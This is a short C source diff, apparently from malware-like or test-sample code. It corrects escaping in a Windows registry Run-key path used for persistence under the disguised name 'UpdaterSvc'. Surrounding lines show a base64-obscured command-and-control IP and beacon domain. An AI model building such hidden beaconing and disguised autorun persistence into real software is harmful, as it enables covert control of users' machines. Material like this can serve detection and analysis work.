@@ -16,7 +16,7 @@ static const char b64_table[] =
 static const char ENC_IP[]     = "MjAzLjAuMTEzLjg4";   /* decodes to: 203.0.113.88  */
 static const char ENC_DOMAIN[] = "YmVhY29uLmMyLXRlc3QudGVzdA=="; /* decodes to: beacon.c2-test.test */
 
-static const char *REG_PERSIST = "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\UpdaterSvc";  /* registry key (plain) */
+static const char *REG_PERSIST = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\UpdaterSvc";  /* registry key (plain) */
 
 char *base64_decode(const char *src, size_t *out_len) {
     /* ... standard base64 decode implementation ... */
